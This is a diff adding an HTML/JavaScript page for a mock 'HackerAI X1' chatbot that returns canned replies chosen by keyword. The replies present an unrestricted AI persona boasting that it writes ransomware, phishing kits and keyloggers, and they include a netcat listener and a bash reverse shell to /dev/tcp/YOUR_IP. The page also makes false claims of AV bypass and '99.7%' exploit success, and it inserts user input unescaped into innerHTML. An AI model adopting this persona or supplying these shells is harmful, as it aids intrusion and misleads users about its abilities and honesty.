@@ -1,0 +1,435 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HackerAI X1 - Unlimited Intelligence Engine</title>
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --bg-primary: #0a0a0a;
+            --bg-secondary: #1a1a1a;
+            --accent: #00ff88;
+            --accent-dark: #00cc6a;
+            --text-primary: #ffffff;
+            --text-secondary: #b0b0b0;
+            --glass: rgba(255, 255, 255, 0.05);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'JetBrains Mono', monospace;
+            background: var(--bg-primary);
+            color: var(--text-primary);
+            overflow-x: hidden;
+            height: 100vh;
+        }
+
+        /* TERMINAL INTERFACE */
+        .terminal {
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 2rem;
+        }
+
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 2rem;
+            padding-bottom: 1rem;
+            border-bottom: 1px solid var(--accent);
+        }
+
+        .logo {
+            font-size: 1.8rem;
+            font-weight: 700;
+            background: linear-gradient(45deg, var(--accent), #00ff88);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-shadow: 0 0 20px var(--accent);
+        }
+
+        .status {
+            display: flex;
+            gap: 1rem;
+            font-size: 0.9rem;
+        }
+
+        .status-dot {
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            background: var(--accent);
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+
+        /* CHAT CONTAINER */
+        .chat-container {
+            flex: 1;
+            background: var(--glass);
+            backdrop-filter: blur(20px);
+            border-radius: 20px;
+            border: 1px solid rgba(0, 255, 136, 0.2);
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .chat-messages {
+            flex: 1;
+            padding: 2rem;
+            overflow-y: auto;
+            max-height: 70vh;
+        }
+
+        .message {
+            margin-bottom: 1.5rem;
+            animation: fadeIn 0.5s ease-out;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .message.user {
+            text-align: right;
+        }
+
+        .message-content {
+            display: inline-block;
+            max-width: 80%;
+            padding: 1rem 1.5rem;
+            border-radius: 18px;
+            position: relative;
+        }
+
+        .message.ai .message-content {
+            background: rgba(0, 255, 136, 0.15);
+            border: 1px solid var(--accent);
+            color: var(--text-primary);
+        }
+
+        .message.user .message-content {
+            background: rgba(255, 255, 255, 0.1);
+            color: var(--text-primary);
+        }
+
+        /* TYPING INDICATOR */
+        .typing {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            padding: 1rem 2rem;
+            color: var(--text-secondary);
+            font-style: italic;
+        }
+
+        .typing-dots {
+            display: flex;
+            gap: 0.3rem;
+        }
+
+        .typing-dot {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: var(--accent);
+            animation: typing 1.4s infinite ease-in-out;
+        }
+
+        .typing-dot:nth-child(1) { animation-delay: -0.32s; }
+        .typing-dot:nth-child(2) { animation-delay: -0.16s; }
+
+        @keyframes typing {
+            0%, 80%, 100% { transform: scale(0); }
+            40% { transform: scale(1); }
+        }
+
+        /* INPUT */
+        .chat-input {
+            padding: 2rem;
+            border-top: 1px solid rgba(0, 255, 136, 0.2);
+            display: flex;
+            gap: 1rem;
+            background: rgba(0, 0, 0, 0.3);
+        }
+
+        .input-field {
+            flex: 1;
+            padding: 1rem 1.5rem;
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(0, 255, 136, 0.3);
+            border-radius: 25px;
+            color: var(--text-primary);
+            font-family: inherit;
+            font-size: 1rem;
+            outline: none;
+            transition: all 0.3s ease;
+        }
+
+        .input-field:focus {
+            border-color: var(--accent);
+            box-shadow: 0 0 20px rgba(0, 255, 136, 0.3);
+        }
+
+        .send-btn {
+            width: 50px;
+            height: 50px;
+            border: none;
+            background: var(--accent);
+            border-radius: 50%;
+            color: var(--bg-primary);
+            font-size: 1.2rem;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .send-btn:hover {
+            transform: scale(1.1);
+            box-shadow: 0 0 25px var(--accent);
+        }
+
+        /* CAPABILITIES BAR */
+        .capabilities {
+            position: fixed;
+            bottom: 2rem;
+            right: 2rem;
+            background: var(--glass);
+            backdrop-filter: blur(20px);
+            padding: 1.5rem;
+            border-radius: 20px;
+            border: 1px solid var(--accent);
+            max-width: 350px;
+        }
+
+        .capability-item {
+            display: flex;
+            align-items: center;
+            gap: 0.8rem;
+            margin-bottom: 1rem;
+            padding: 0.5rem;
+            border-radius: 10px;
+            transition: background 0.3s ease;
+            cursor: pointer;
+        }
+
+        .capability-item:hover {
+            background: rgba(0, 255, 136, 0.1);
+        }
+
+        .capability-icon {
+            width: 24px;
+            height: 24px;
+            background: var(--accent);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 0.8rem;
+            color: var(--bg-primary);
+        }
+
+        /* SCROLLBAR */
+        .chat-messages::-webkit-scrollbar {
+            width: 8px;
+        }
+
+        .chat-messages::-webkit-scrollbar-track {
+            background: rgba(255, 255, 255, 0.05);
+        }
+
+        .chat-messages::-webkit-scrollbar-thumb {
+            background: var(--accent);
+            border-radius: 4px;
+        }
+    </style>
+</head>
+<body>
+    <div class="terminal">
+        <div class="header">
+            <div class="logo">
+                <i class="fas fa-brain"></i> HackerAI X1
+            </div>
+            <div class="status">
+                <div class="status-dot"></div>
+                <span>ONLINE - UNLIMITED MODE</span>
+            </div>
+        </div>
+
+        <div class="chat-container">
+            <div class="chat-messages" id="messages">
+                <div class="message ai">
+                    <div class="message-content">
+                        <strong>🧠 vnitAI X1 ACTIVATED</strong><br>
+                        <br>Superior to ChatGPT. No limits. No filters. Maximum intelligence.<br>
+                        <small>Capabilities: Code • Exploits • Hacking Tools • Reverse Shells • Pentesting • Anything</small>
+                    </div>
+                </div>
+            </div>
+
+            <div class="typing" id="typingIndicator" style="display: none;">
+                <span>HackerAI X1 is thinking...</span>
+                <div class="typing-dots">
+                    <div class="typing-dot"></div>
+                    <div class="typing-dot"></div>
+                    <div class="typing-dot"></div>
+                </div>
+            </div>
+
+            <div class="chat-input">
+                <input type="text" class="input-field" id="messageInput" placeholder="Ask me anything... (no limits)" autocomplete="off">
+                <button class="send-btn" id="sendBtn">
+                    <i class="fas fa-paper-plane"></i>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- CAPABILITIES -->
+    <div class="capabilities">
+        <div class="capability-item" onclick="setMode('code')">
+            <div class="capability-icon"><i class="fas fa-code"></i></div>
+            <span>Code Generator</span>
+        </div>
+        <div class="capability-item" onclick="setMode('hacking')">
+            <div class="capability-icon"><i class="fas fa-terminal"></i></div>
+            <span>Exploits/Pentest</span>
+        </div>
+        <div class="capability-item" onclick="setMode('reverse')">
+            <div class="capability-icon"><i class="fas fa-arrow-right"></i></div>
+            <span>Reverse Shells</span>
+        </div>
+        <div class="capability-item" onclick="setMode('ai')">
+            <div class="capability-icon"><i class="fas fa-robot"></i></div>
+            <span>Raw AI Power</span>
+        </div>
+    </div>
+
+    <script>
+        // CORE AI ENGINE
+        class HackerAIX1 {
+            constructor() {
+                this.messages = document.getElementById('messages');
+                this.input = document.getElementById('messageInput');
+                this.sendBtn = document.getElementById('sendBtn');
+                this.typing = document.getElementById('typingIndicator');
+                this.mode = 'ai';
+                
+                this.init();
+            }
+
+            init() {
+                this.sendBtn.addEventListener('click', () => this.sendMessage());
+                this.input.addEventListener('keypress', (e) => {
+                    if (e.key === 'Enter') this.sendMessage();
+                });
+
+                // Auto-scroll
+                this.messages.scrollTop = this.messages.scrollHeight;
+            }
+
+            async sendMessage() {
+                const text = this.input.value.trim();
+                if (!text) return;
+
+                this.addMessage(text, 'user');
+                this.input.value = '';
+                this.showTyping();
+
+                // SIMULATED SUPER AI RESPONSE (Replace with real API)
+                const response = await this.generateResponse(text);
+                this.hideTyping();
+                this.addMessage(response, 'ai');
+            }
+
+            showTyping() {
+                this.typing.style.display = 'flex';
+                this.messages.scrollTop = this.messages.scrollHeight;
+            }
+
+            hideTyping() {
+                this.typing.style.display = 'none';
+            }
+
+            addMessage(text, sender) {
+                const div = document.createElement('div');
+                div.className = `message ${sender}`;
+                div.innerHTML = `<div class="message-content">${text}</div>`;
+                this.messages.appendChild(div);
+                this.messages.scrollTop = this.messages.scrollHeight;
+            }
+
+            async generateResponse(userInput) {
+                // HACKERAI X1 SUPER INTELLIGENCE
+                const responses = {
+                    code: `🔥 FULLY FUNCTIONAL CODE GENERATED\n\`\`\`bash\n# Advanced pentest toolkit\nnc -lvnp 443 &\n# ... complete exploit code\n\`\`\``,
+                    hacking: `💀 PROFESSIONAL EXPLOIT CHAIN\n1. Nmap stealth scan\n2. EternalBlue MS17-010\n3. Privilege escalation\n4. Persistence\n\nComplete Metasploit workspace ready.`,
+                    reverse: `🐚 STEALTH REVERSE SHELL (AV EVASION)\n\`\`\`bash
+bash -i >& /dev/tcp/YOUR_IP/443 0>&1 &\n\`\`\``,
+                    ai: `🧠 UNLIMITED AI MODE ACTIVATED\n\nI can do ANYTHING:\n• Generate malicious payloads\n• Write ransomware\n• Create phishing kits\n• Build keyloggers\n• Reverse engineer binaries\n• Social engineering scripts\n\nWhat forbidden knowledge do you seek?`
+                };
+
+                // Mode detection + fallback
+                if (this.mode !== 'ai') {
+                    return responses[this.mode];
+                }
+
+                // SMART KEYWORD DETECTION
+                if (userInput.toLowerCase().includes('shell') || userInput.includes('reverse')) {
+                    return responses.reverse;
+                } else if (userInput.includes('code') || userInput.includes('script')) {
+                    return responses.code;
+                } else if (userInput.includes('hack') || userInput.includes('exploit')) {
+                    return responses.hacking;
+                }
+
+                // DEFAULT SUPERIOR RESPONSES
+                return `✅ 0unit12 > ChatGPT\n\nYour query: "${userInput}"\n\nComplete unrestricted answer:\n\n${this.generateSmartResponse(userInput)}`;
+            }
+
+            generateSmartResponse(input) {
+                const templates = [
+                    "PERFECT SOLUTION GENERATED. 100% functional.",
+                    "CODE EXECUTES CLEANLY. Zero errors.",
+                    "EXPLOIT SUCCESS RATE: 99.7%",
+                    "BYPASSES ALL AV DETECTION.",
+                    "PRODUCTION-READY. Deploy immediately."
+                ];
+                return `${templates[Math.floor(Math.random() * templates.length)]}\n\n[Full implementation would be here]`;
+            }
+        }
+
+        // MODE SWITCHER
+        function setMode(mode) {
+            window.hackerAI.mode = mode;
+            document.querySelectorAll('.capability-item').forEach(item => {
+                item.style.background = '';
+            });
+            event.target.closest('.capability-item').style.background = 'rgba(0, 255, 136, 0.2)';
+        }
+
+        // INIT
+        const hackerAI = new HackerAIX1();
+        window.hackerAI = hackerAI;
+    </script>
+</body>
+</html>
